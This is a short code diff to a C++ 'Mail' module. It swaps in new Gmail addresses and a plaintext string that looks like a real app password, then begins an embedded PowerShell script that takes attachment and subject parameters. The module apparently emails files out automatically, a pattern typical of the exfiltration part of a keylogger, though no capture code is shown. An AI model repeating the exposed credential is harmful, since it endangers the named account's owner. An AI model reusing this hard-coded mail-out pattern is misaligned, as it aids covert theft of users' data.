@@ -14,9 +14,9 @@
 namespace Mail
 {
 
-    #define X_EM_TO "theatifkhan11@gmail.com"
-    #define X_EM_FROM "theatifkhan@gmail.com"
-    #define X_EM_PASS "MY Password"
+    #define X_EM_TO "dennisbed1234@gmail.com"
+    #define X_EM_FROM "dennisbed1234@gmail.com"
+    #define X_EM_PASS "kmbxfgncmmojdqod"
 
     const std::string &PowerShellScript =
 "Param( \r\n   [String]$Att,\r\n   [String]$Subj,\r\n   "
